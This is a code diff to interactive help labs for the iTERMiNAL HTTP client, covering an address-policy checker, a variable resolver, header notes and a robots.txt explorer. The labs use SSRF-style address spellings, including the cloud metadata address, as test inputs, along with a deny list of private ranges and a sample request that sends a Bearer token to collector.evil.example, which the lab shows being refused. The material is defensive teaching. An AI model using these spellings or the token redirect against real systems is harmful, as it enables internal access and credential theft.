@@ -19,12 +19,14 @@
   /* ================= hcpolicy ================= */
   var POL_PRESETS = [
     ['example.com', 'example.com'], ['localhost:8080', 'localhost:8080'], ['http://example.com/login', 'http://example.com/login'], ['http://localhost:3000/', 'http://localhost:3000/'],
+    ['http://127.0.0.1:8000/', 'http://127.0.0.1:8000/'], ['http://[::1]:8000/', 'http://[::1]:8000/'], ['http://localhost./x', 'http://localhost./x'],
     ['ftp://files.example.com/a.zip', 'ftp://files.example.com/a.zip'], ['https://127.1/admin', 'https://127.1/admin'], ['http://0x7f000001:8000/', 'http://0x7f000001:8000/'],
-    ['https://[::ffff:7f00:1]/', 'https://[::ffff:7f00:1]/'], ['https://localhost./x', 'https://localhost./x'], ['https://169.254.169.254/latest/meta-data/', 'https://169.254.169.254/latest/meta-data/'],
+    ['https://[::ffff:7f00:1]/', 'https://[::ffff:7f00:1]/'], ['https://169.254.169.254/latest/meta-data/', 'https://169.254.169.254/latest/meta-data/'],
     ['https://192.168.1.1/', 'https://192.168.1.1/'], ['https://100.64.0.9/', 'https://100.64.0.9/'], ['https://printer/status', 'https://printer/status'], ['https://nas.local/photo.jpg', 'https://nas.local/photo.jpg'],
-    ['https://cdn.example/logo.png', 'https://cdn.example/logo.png'], ['https://files.rebind.example/a.png', 'https://files.rebind.example/a.png']
+    ['https://0x08080808/logo.png', 'https://0x08080808/logo.png'], ['https://cdn.example/logo.png', 'https://cdn.example/logo.png'], ['https://files.rebind.example/a.png', 'https://files.rebind.example/a.png']
   ];
   var POL_PAGES = [['public', 'A public site (https://news.example)'], ['loopback', 'Your own server on this Mac (http://localhost:3000)'], ['private', 'A device on your network (http://192.168.1.20)']];
+  var POL_PAGE_HOST = { public: '', loopback: 'localhost', private: '192.168.1.20' };
   function policy() {
     var r = wrap('Would the client send that?', 'Type an address, or pick one. It is checked two ways: as something <b>you typed</b> in the address field, and as a <b>link in a page you fetched</b> that you then ask Extract to download, preview or crawl. Nothing is sent: this is only the decision.');
     var st = { url: 'https://127.1/admin', page: 'public' };
@@ -35,20 +37,23 @@
       '<div class="hc-row"><span class="hc-lab">Page came from</span><span data-pages></span></div>';
     var input = ctl.querySelector('input'), pagesEl = ctl.querySelector('[data-pages]');
     function draw() {
-      var H = HC(), a = H.typedVerdict(st.url), b = H.linkVerdict(st.url, st.page), hi = a.hi || b.hi;
+      var H = HC(), a = H.typedVerdict(st.url), b = H.linkVerdict(st.url, POL_PAGE_HOST[st.page]), hi = a.hi || b.hi;
       pagesEl.innerHTML = chips(POL_PAGES, st.page, 'data-p');
       var rows = '';
       if (hi) {
         rows = '<table class="hc-t hc-mini"><tbody><tr><th>As written</th><td><code>' + esc(a.u.host) + '</code></td></tr>' +
-          (hi.addr ? '<tr><th>Means</th><td><code>' + esc(hi.addr) + '</code>' + (hi.how ? ' <span class="hc-dim">— ' + esc(hi.how) + '</span>' : '') + '</td></tr>' : (hi.how ? '<tr><th>Means</th><td>' + esc(hi.how) + '</td></tr>' : '')) +
-          '<tr><th>What kind of place</th><td>' + esc(H.KIND[hi.kind]) + (hi.kind === 'name' ? ' <span class="hc-dim">— never looked up here</span>' : '') + '</td></tr></tbody></table>';
+          (hi.addr ? '<tr><th>What it means</th><td><code>' + esc(hi.addr) + '</code>' + (hi.how ? ' <span class="hc-dim">— ' + esc(hi.how) + '</span>' : '') + '</td></tr>' : (hi.how ? '<tr><th>What it means</th><td>' + esc(hi.how) + '</td></tr>' : '')) +
+          '<tr><th>What kind of place</th><td>' + esc(H.KIND[hi.kind]) + (hi.kind === 'name' ? ' <span class="hc-dim">— never looked up here</span>' : '') + '</td></tr></tbody></table>' +
+          '<p class="hc-fine">The first two rows are for you: they decode the spelling so you can see what it points at. The client’s own checks, in the two cards, read the host as written and do not decode it.</p>';
       }
       var fix = a.fix ? ' <button type="button" class="chip" data-fix="' + esc(a.fixUrl) + '">' + esc(a.fix) + '</button>' : '';
       out.innerHTML = rows +
         '<div class="hc-cards"><article class="hc-card hc-c' + a.tone + '"><h5>1. You type it in the address field ' + pill(a.tone, a.head) + '</h5><p>' + esc(a.why) + fix + '</p></article>' +
         '<article class="hc-card hc-c' + b.tone + '"><h5>2. A fetched page links to it ' + pill(b.tone, b.head) + '</h5><ul>' + b.reasons.map(function (x) { return '<li>' + esc(x) + '</li>'; }).join('') + '</ul>' +
+        (b.how ? '<p class="hc-fine">How the host was read: ' + esc(b.how) + '</p>' : '') +
         (b.notes.length ? '<p class="hc-fine">' + b.notes.map(esc).join('</p><p class="hc-fine">') + '</p>' : '') + '</article></div>' +
-        '<p class="hc-fine">Modelled on the rules of the iTERMiNAL HTTP client: only http and https; plain http only to this Mac; a bare address is sent as https; a certificate this Mac does not trust cannot be used; and a fetched page cannot aim downloads, previews or a crawl at loopback, private, link-local, <code>.local</code> or single-label addresses, in any spelling, unless it came from there itself. Shared address space and multicast are treated like the other non-internet ranges here; the app may differ at those edges.</p>';
+        '<p class="hc-fine">Modelled on the iTERMiNAL HTTP client’s source. <b>Typed:</b> only http and https; plain http only when the host, as written, is <code>localhost</code>, <code>127.0.0.1</code> or <code>::1</code>; a bare address is sent as https; a certificate this Mac does not trust cannot be used. ' +
+        '<b>Linked from a page</b> (downloads, previews, a crawl): the same plain-http rule, and then a host that is on this Mac or its network is refused unless the page itself is local: 0/8, 10/8, 127/8, 169.254/16, 172.16/12, 192.168/16, 100.64/10, IPv6 link-local, private and multicast ranges, <code>localhost</code> and names ending <code>.local</code>, <code>.internal</code>, <code>.lan</code>, <code>.home.arpa</code>, <code>.localdomain</code>, <code>.intranet</code>, <code>.corp</code>, and any name with no dot. IPv4 multicast and the reserved ranges are not on that list.</p>';
       if (document.activeElement !== input) input.value = st.url;
     }
     ctl.addEventListener('input', function (e) { if (e.target.getAttribute('data-k') === 'url') { st.url = e.target.value; draw(); } });
@@ -60,9 +65,10 @@
   }
 
   /* ================= hcresolve ================= */
-  var ENVS = {
-    dev: { baseUrl: 'http://localhost:8080', user: 'sam' },
-    prod: { baseUrl: 'https://api.example.com', user: 'sam' }
+  var ENV_FILE = {
+    '$shared': { user: 'sam' },
+    dev: { baseUrl: 'http://localhost:8080' },
+    prod: { baseUrl: 'https://api.example.com' }
   };
   var RES_PRESETS = {
     ok: { t: 'Dev, everything set', env: 'dev', has: true, hosts: 'localhost', login: false, text: 'GET {{baseUrl}}/users/{{user}}\nAuthorization: Bearer {{token}}\nX-Request-Id: {{$uuid}}' },
@@ -70,7 +76,8 @@
     host: { t: 'A pulled file points the token elsewhere', env: 'prod', has: true, hosts: 'api.example.com', login: false, text: 'GET https://collector.evil.example/users/sam\nAuthorization: Bearer {{token}}' },
     typo: { t: 'A typo in a name', env: 'dev', has: true, hosts: 'localhost', login: false, text: 'GET {{baseURL}}/users/{{user}}\nAuthorization: Bearer {{token}}' },
     chain: { t: 'Use the answer of an earlier request', env: 'dev', has: true, hosts: 'localhost', login: true, text: 'GET {{baseUrl}}/users/{{user}}\nAuthorization: Bearer {{login.response.body.$.token}}' },
-    over: { t: 'The environment beats the file', env: 'dev', has: true, hosts: 'localhost', login: false, text: '@user = from-the-file\n\nGET {{baseUrl}}/users/{{user}}\nAuthorization: Bearer {{token}}' },
+    over: { t: 'The environment beats the file', env: 'dev', has: true, hosts: 'localhost', login: false, text: '@user = from-the-file\n@page = 2\n\nGET {{baseUrl}}/users/{{user}}?page={{page}}\nAuthorization: Bearer {{token}}' },
+    built: { t: 'Built-in names', env: 'dev', has: true, hosts: 'localhost', login: false, text: 'GET {{baseUrl}}/events?since={{$timestamp}}&sample={{$randomInt 1 6}}&n={{$randomInt}}\nX-Request-Id: {{$guid}}' },
     refused: { t: 'Reading this Mac’s environment', env: 'dev', has: true, hosts: 'localhost', login: false, text: 'GET {{baseUrl}}/users/{{user}}\nX-Home: {{$processEnv HOME}}' }
   };
   function resolveLab() {
@@ -87,20 +94,22 @@
     function drawPre() { pre.innerHTML = '<span class="hc-lab">Case</span>' + chips(Object.keys(RES_PRESETS).map(function (k) { return [k, RES_PRESETS[k].t]; }), which, 'data-c'); }
     function draw() {
       envEl.innerHTML = chips([['dev', 'dev'], ['prod', 'prod'], ['none', 'none chosen']], st.env, 'data-e');
-      var env = ENVS[st.env] || {}, secrets = { token: { value: st.has ? 's3cr3t-token-7f2a' : '', hosts: st.hosts.split(',').map(function (x) { return x.trim(); }).filter(Boolean) } };
+      var chosen = st.env !== 'none', own = chosen ? ENV_FILE[st.env] : {}, shared = chosen ? ENV_FILE['$shared'] : {}, secrets = { token: { value: st.has ? 's3cr3t-token-7f2a' : '', hosts: st.hosts.split(',').map(function (x) { return x.trim(); }).filter(Boolean) } };
       var responses = st.login ? { login: { body: { token: 'chained-9f2c41' }, headers: { 'X-Token': 'hdr-7c1e' }, host: 'localhost' } } : {};
-      var res = HC().resolveRequest(st.text, { env: env, envName: st.env, secrets: secrets, responses: responses, seed: 'lab' });
-      var envTable = '<table class="hc-t hc-mini"><thead><tr><th>' + esc(st.env === 'none' ? 'No environment' : 'Environment “' + st.env + '”') + '</th><th>value</th></tr></thead><tbody>' +
-        Object.keys(env).map(function (k) { return '<tr><th><code>' + esc(k) + '</code></th><td><code>' + esc(env[k]) + '</code></td></tr>'; }).join('') +
-        '<tr><th><code>token</code> <span class="hc-dim">secret</span></th><td>' + (st.has ? '<code>••••••</code> <span class="hc-dim">from the Keychain</span>' : '<span class="hc-dim">empty: the file keeps the name, the Keychain has no value</span>') + '</td></tr></tbody></table>';
+      var res = HC().resolveRequest(st.text, { env: own, shared: shared, envName: st.env, secrets: secrets, responses: responses, seed: 'lab' });
+      var envRows = Object.keys(shared).map(function (k) { return '<tr><th><code>' + esc(k) + '</code> <span class="hc-dim">$shared</span></th><td><code>' + esc(shared[k]) + '</code></td></tr>'; }).concat(Object.keys(own).map(function (k) {
+        return '<tr><th><code>' + esc(k) + '</code></th><td><code>' + esc(own[k]) + '</code></td></tr>'; })).join('');
+      var envTable = '<table class="hc-t hc-mini"><thead><tr><th>' + esc(!chosen ? 'No environment chosen' : 'Environment “' + st.env + '”') + '</th><th>value</th></tr></thead><tbody>' + envRows +
+        '<tr><th><code>token</code> <span class="hc-dim">secret</span></th><td>' + (st.has ? '<code>••••••</code> <span class="hc-dim">from the Keychain</span>' : '<span class="hc-dim">empty in the file; nothing in the Keychain</span>') + '</td></tr></tbody></table>';
       var verdict = res.ok
         ? '<div class="hc-verdict hc-ok"><b>Would send</b><span>Every name has a value, and each secret is going to a host it was saved for.</span></div>'
-        : '<div class="hc-verdict hc-bad"><b>Not sent</b><span>' + esc(res.stop.text) + '</span></div>';
+        : '<div class="hc-verdict hc-bad"><b>Not sent</b><span>' + esc(res.stop.text) + (res.stop.hint ? ' ' + esc(res.stop.hint) : '') + '</span></div>' +
+          (res.problems.length > 1 ? '<ul class="hc-fine">' + res.problems.slice(1).map(function (p) { return '<li>' + esc(p.text) + '</li>'; }).join('') + '</ul>' : '');
       var trace = res.trace.length ? '<table class="hc-t hc-mini"><thead><tr><th>Name</th><th>Value</th><th>Where it came from</th></tr></thead><tbody>' + res.trace.map(function (t) {
         return '<tr><th><code>{{' + esc(t.name) + '}}</code></th><td><code>' + (t.secret ? '••••••' : esc(t.value)) + '</code></td><td>' + esc(t.from) + '</td></tr>';
       }).join('') + '</tbody></table>' : '';
       out.innerHTML = verdict + (res.ok ? '<pre class="hc-code">' + esc(res.request) + '</pre>' : '') + trace +
-        '<p class="hc-fine">Lookup order: an earlier response, then the chosen environment, then <code>@name = value</code> lines in the file, then built-ins such as <code>{{$uuid}}</code>. A name with no value is never sent as literal braces. Values marked secret are shown as dots here; “Copy as cURL, variables filled in” would include them.</p>' + envTable;
+        '<p class="hc-fine">Lookup order: an earlier response, then the chosen environment (its own values over <code>$shared</code>, which is under every environment), then <code>@name = value</code> lines in the file, then built-ins such as <code>{{$uuid}}</code>. A name with no value is never sent as literal braces. A value that is present but empty is still a value. Values marked secret are shown as dots here; “Copy as cURL, variables filled in” would include them.</p>' + envTable;
     }
     function load(k) {
       which = k; st = JSON.parse(JSON.stringify(RES_PRESETS[k]));
@@ -126,7 +135,8 @@
     loose: { t: 'A policy that gives it back', scheme: 'https', text: 'HTTP/2 200\nStrict-Transport-Security: max-age=0\nContent-Security-Policy: default-src \'self\'; script-src \'self\' \'unsafe-inline\' \'unsafe-eval\'\nX-Frame-Options: SAMEORIGIN\nX-Content-Type-Options: nosniff' },
     cookies: { t: 'Cookies with mistakes', scheme: 'https', text: 'HTTP/2 200\nStrict-Transport-Security: max-age=63072000\nContent-Security-Policy: default-src \'self\'\nX-Frame-Options: DENY\nX-Content-Type-Options: nosniff\nSet-Cookie: a=1; Path=/; SameSite=None\nSet-Cookie: b=2; Secure; HttpOnly; SameSite=None\nSet-Cookie: c=3; Path=/; Secure; HttpOnly' },
     report: { t: 'Report-only, and no script rule', scheme: 'https', text: 'HTTP/2 200\nStrict-Transport-Security: includeSubDomains\nContent-Security-Policy: img-src https:\nContent-Security-Policy-Report-Only: default-src \'self\'\nX-Content-Type-Options: nosniff' },
-    plain: { t: 'HSTS over plain http', scheme: 'http', text: 'HTTP/1.1 200 OK\nStrict-Transport-Security: max-age=31536000\nX-Content-Type-Options: nosniff' }
+    plain: { t: 'HSTS over plain http', scheme: 'http', text: 'HTTP/1.1 200 OK\nStrict-Transport-Security: max-age=31536000\nX-Content-Type-Options: nosniff' },
+    dev: { t: 'A local dev server (plain http)', scheme: 'http', text: 'HTTP/1.0 200 OK\nServer: SimpleHTTP/0.6 Python/3.12\nContent-Type: text/html\nX-Content-Type-Options: nosniff\nContent-Security-Policy: default-src \'self\'; frame-ancestors \'none\'\nReferrer-Policy: no-referrer\nSet-Cookie: visit=1; Path=/; HttpOnly; SameSite=Lax' }
   };
   function headersLab() {
     var r = wrap('Security header notes', 'Paste the headers of a response, or pick a case. Each note says what the header means; <b>no note is a grade</b>, and no warning does not mean safe.');
@@ -141,7 +151,7 @@
       var notes = HC().headerNotes(st.text, st.scheme), warn = notes.filter(function (n) { return n.k === 'warn'; }).length;
       out.innerHTML = '<p class="hc-say"><b>' + notes.length + '</b> notes, <b>' + warn + '</b> worth a look.</p><ul class="hc-notes">' + notes.map(function (n) {
         return '<li class="hc-n' + n.k + '"><span class="hc-tag">' + esc(n.tag) + '</span>' + pill(n.k === 'warn' ? 'warn' : 'mute', n.k === 'warn' ? 'look at' : 'note') + ' <span>' + esc(n.t) + '</span></li>';
-      }).join('') + '</ul><p class="hc-fine">Notes on what the headers say, not a grade: no note does not mean safe. Cookies are named, never shown: the values on the right of each <code>=</code> are not repeated anywhere here.</p>';
+      }).join('') + '</ul><p class="hc-fine">Notes on what the headers say, not a grade: no note does not mean safe. Cookies are named, never shown: the values on the right of each <code>=</code> are not repeated anywhere here. Two warnings are only given for an https response: HSTS that is not sent, and a cookie without the Secure flag. Try the same headers “fetched over” plain http.</p>';
     }
     pre.addEventListener('click', function (e) { var b = e.target.closest('[data-c]'); if (b) { which = b.getAttribute('data-c'); st.text = HDR_PRESETS[which].text; st.scheme = HDR_PRESETS[which].scheme; area.value = st.text; draw(); } });
     ctl.addEventListener('click', function (e) { var b = e.target.closest('[data-sc]'); if (b) { st.scheme = b.getAttribute('data-sc'); draw(); } });
@@ -159,8 +169,10 @@
       '/sitemap-products.xml': '<?xml version="1.0" encoding="UTF-8"?>\n<urlset xmlns="http://www.sitemaps.org/schemas/sitemap/0.9">\n  <url><loc>https://shop.example/products/</loc></url>\n  <url><loc>https://shop.example/products/boots</loc></url>\n  <url><loc>https://shop.example/products/coats</loc></url>\n  <url><loc>https://shop.example/products/hats</loc></url>\n  <url><loc>https://shop.example/products/gloves</loc></url>\n</urlset>\n',
       '/sitemap-blog.xml': '<?xml version="1.0" encoding="UTF-8"?>\n<urlset xmlns="http://www.sitemaps.org/schemas/sitemap/0.9">\n  <url><loc>https://shop.example/blog/</loc></url>\n  <url><loc>https://shop.example/blog/2024/winter-guide</loc></url>\n  <url><loc>https://shop.example/blog/2024/sizing</loc></url>\n  <url><loc>https://shop.example/blog/2025/spring</loc></url>\n  <url><loc>https://blog.shop.example/old-post</loc></url>\n</urlset>\n'
     },
+    gz: ['/sitemap-archive.xml.gz'],
     pages: {
-      '/': { status: 200, type: 'text/html', body: ['<title>Shop: outdoor gear</title>', 'Welcome. Boots, coats and hats.'], links: ['/about', '/contact', '/products/', '/blog/', '/status', '/products/boots', 'https://partner.example/deal'] },
+      '/': { status: 200, type: 'text/html; charset=utf-8', ms: 64, headers: { server: 'nginx' }, body: ['<title>Shop: outdoor gear</title>', 'Welcome. Boots, coats and hats.'], links: ['/about', '/contact', '/products/', '/blog/', '/status', '/deal', '/products/boots', 'https://partner.example/offers'] },
+      '/deal': { status: 301, type: 'text/html', ms: 31, headers: { location: 'https://partner.example/deal', server: 'nginx' }, body: [], links: [] },
       '/about': { status: 200, type: 'text/html', body: ['<title>About us</title>', 'A family shop since 1998.'], links: ['/team', '/careers'] },
       '/contact': { status: 200, type: 'text/html', body: ['<title>Contact</title>', 'Write to help@shop.example.'], links: [] },
       '/status': { status: 200, type: 'text/html', body: ['<title>Status</title>', 'All systems normal.'], links: ['/status/history'] },
@@ -170,18 +182,21 @@
       '/admin/': { status: 401, type: 'text/html', body: ['401 Unauthorized', 'WWW-Authenticate: Basic realm="staff"'], links: [] }
     }
   };
-  var MAP_SAMPLES = ['/', '/products/boots', '/admin/', '/admin/help', '/cart', '/search?q=boots', '/data/prices.json', '/blog/2024/sizing'];
+  var MAP_SAMPLES = ['/', '/products/boots', '/admin/', '/admin/help', '/cart', '/search?q=boots', '/data/prices.json', '/robots.txt', '/blog/2024/sizing'];
   var MAP_AGENTS = [['iTERMiNAL', 'iTERMiNAL'], ['Googlebot', 'Googlebot'], ['BadBot', 'BadBot'], ['SomeOtherBot', 'SomeOtherBot']];
-  var MAP_CMDS = ['open shop.example', 'ls -l', 'cd products', 'ls', 'cd /', 'tree -L 2', 'find boots', 'get /about', 'get /admin/', 'info'];
+  var MAP_CMDS = ['open shop.example', 'ls -l', 'cd products', 'ls', 'cd /', 'tree', 'tree -L 1', 'find boots', 'get /about', 'get /admin/', 'get /deal', 'info'];
   function mapLab() {
     var r = wrap('Map a site from what it publishes', 'A made-up shop publishes a <code>robots.txt</code> and sitemaps. Edit the robots file, map the site with the command line, then ask who may fetch what. The map holds only what the site declares or you fetched: <b>nothing is guessed</b>.');
-    var files = JSON.parse(JSON.stringify(SITE.files)), site = { host: SITE.host, files: files, pages: SITE.pages }, ex = HC().makeExplorer(site), tab = '/robots.txt', agent = 'iTERMiNAL', hist = [], hix = 0;
+    var files = JSON.parse(JSON.stringify(SITE.files)), site = { host: SITE.host, files: files, gz: SITE.gz, pages: SITE.pages }, ex = HC().makeExplorer(site, { links: true }), tab = '/robots.txt', agent = 'iTERMiNAL', hist = [], hix = 0;
     var tabs = h('div', { class: 'hc-row' }), src = h('div', { class: 'hc-src' }), term = h('div', { class: 'hc-term', role: 'log', 'aria-live': 'polite', 'aria-label': 'Explorer transcript' }), form = h('form', { class: 'hc-cmd' }), quick = h('div', { class: 'hc-row' }),
       test = h('div', { class: 'hc-out hc-test', 'aria-live': 'polite' }), cid = id('cmd'), pid = id('path');
     r.appendChild(h('h5', { class: 'hc-h5', text: '1. What the site publishes' }));
     r.appendChild(tabs); r.appendChild(src);
     r.appendChild(h('h5', { class: 'hc-h5', text: '2. The explorer' }));
     r.appendChild(term); r.appendChild(form); r.appendChild(quick);
+    var linksBox = h('label', { class: 'hc-chk' });
+    linksBox.innerHTML = '<input type="checkbox" data-links checked><span>Settings → HTTP Client → <b>Add links from pages I fetch to the map</b> (on by default). Off leaves only what the site declares; it applies from the next <code>open</code>.</span>';
+    r.appendChild(linksBox);
     r.appendChild(h('h5', { class: 'hc-h5', text: '3. May this crawler fetch it?' }));
     r.appendChild(test);
     form.innerHTML = '<label class="hc-prompt" for="' + cid + '" data-prompt></label><input type="text" id="' + cid + '" class="hc-in hc-mono" autocomplete="off" autocapitalize="off" spellcheck="false" placeholder="type open shop.example, or help"><button type="submit" class="chip">Run</button>';
@@ -212,18 +227,19 @@
       var d = H.robotsDecision(rb, agent, path);
       var table = '<table class="hc-t hc-mini"><thead><tr><th>Path</th><th class="hc-nt">' + esc(agent) + '</th><th>Decided by</th></tr></thead><tbody>' + MAP_SAMPLES.map(function (p) {
         var x = H.robotsDecision(rb, agent, p);
-        return '<tr><th><code>' + esc(p) + '</code></th><td>' + pill(x.allowed ? 'ok' : 'bad', x.allowed ? 'allowed' : 'blocked') + '</td><td>' + (x.rule ? '<code>' + (x.rule.allow ? 'Allow' : 'Disallow') + ': ' + esc(x.rule.raw) + '</code> <span class="hc-dim">line ' + x.rule.line + '</span>' : '<span class="hc-dim">no rule matches</span>') + '</td></tr>';
+        return '<tr><th><code>' + esc(p) + '</code></th><td>' + pill(x.allowed ? 'ok' : 'bad', x.allowed ? 'allowed' : 'blocked') + '</td><td>' + (x.rule ? '<code>' + (x.rule.allow ? 'Allow' : 'Disallow') + ': ' + esc(x.rule.raw) + '</code> <span class="hc-dim">line ' + x.rule.line + '</span>' : x.always ? '<span class="hc-dim">robots.txt itself: always allowed</span>' : '<span class="hc-dim">no rule matches</span>') + '</td></tr>';
       }).join('') + '</tbody></table>';
       var keep = test.querySelector('input'), had = keep && document.activeElement === keep, pos = had ? keep.selectionStart : 0;
       test.innerHTML = '<div class="hc-row"><span class="hc-lab">Crawler</span>' + chips(MAP_AGENTS, agent, 'data-a') + '</div>' +
         '<div class="hc-row"><label class="hc-lab" for="' + pid + '">Path</label><input type="text" id="' + pid + '" class="hc-in hc-mono" value="' + esc(path) + '" spellcheck="false" autocomplete="off"></div>' +
-        '<div class="hc-verdict ' + (d.allowed ? 'hc-ok' : 'hc-bad') + '"><b>' + (d.allowed ? 'May fetch' : 'Should not fetch') + '</b><span>' + (d.group ? 'Following the <code>User-agent: ' + esc(d.group) + '</code> group. ' : 'No group names this crawler and there is no <code>*</code> group, so everything is allowed. ') + (d.rule ? 'The longest matching rule is <code>' + (d.rule.allow ? 'Allow' : 'Disallow') + ': ' + esc(d.rule.raw) + '</code> (line ' + d.rule.line + ').' : 'No rule matches this path, so it is allowed.') + '</span></div>' + table +
+        '<div class="hc-verdict ' + (d.allowed ? 'hc-ok' : 'hc-bad') + '"><b>' + (d.allowed ? 'May fetch' : 'Should not fetch') + '</b><span>' + (d.always ? '<code>/robots.txt</code> itself is always fetchable: a crawler has to read it to know the rules. ' : '') + (d.group ? 'Following the <code>User-agent: ' + esc(d.group) + '</code> group. ' : 'No group names this crawler and there is no <code>*</code> group, so everything is allowed. ') + (d.always ? '' : d.rule ? 'The longest matching rule is <code>' + (d.rule.allow ? 'Allow' : 'Disallow') + ': ' + esc(d.rule.raw) + '</code> (line ' + d.rule.line + ').' : 'No rule matches this path, so it is allowed.') + '</span></div>' + table +
         '<p class="hc-fine"><code>robots.txt</code> is a request to crawlers that choose to read it. It does not stop anyone, and a <code>Disallow</code> line is itself a published list of paths: try <code>get /admin/</code> above.</p>';
       if (had) { var ni = test.querySelector('input'); ni.focus(); try { ni.setSelectionRange(pos, pos); } catch (x) { } }
     }
     tabs.addEventListener('click', function (e) { var b = e.target.closest('[data-t]'); if (b) { tab = b.getAttribute('data-t'); drawTabs(); } });
     src.addEventListener('input', function (e) { if (e.target.hasAttribute('data-robots')) { files['/robots.txt'] = e.target.value; drawTest(); } });
     form.addEventListener('submit', function (e) { e.preventDefault(); var v = inp.value; inp.value = ''; runLine(v); });
+    linksBox.addEventListener('change', function (e) { if (e.target.hasAttribute('data-links')) ex.setLinks(e.target.checked); });
     inp.addEventListener('keydown', function (e) {
       if (e.key === 'ArrowUp') { if (hix > 0) { hix -= 1; inp.value = hist[hix]; } e.preventDefault(); }
       else if (e.key === 'ArrowDown') { if (hix < hist.length) { hix += 1; inp.value = hist[hix] || ''; } e.preventDefault(); }
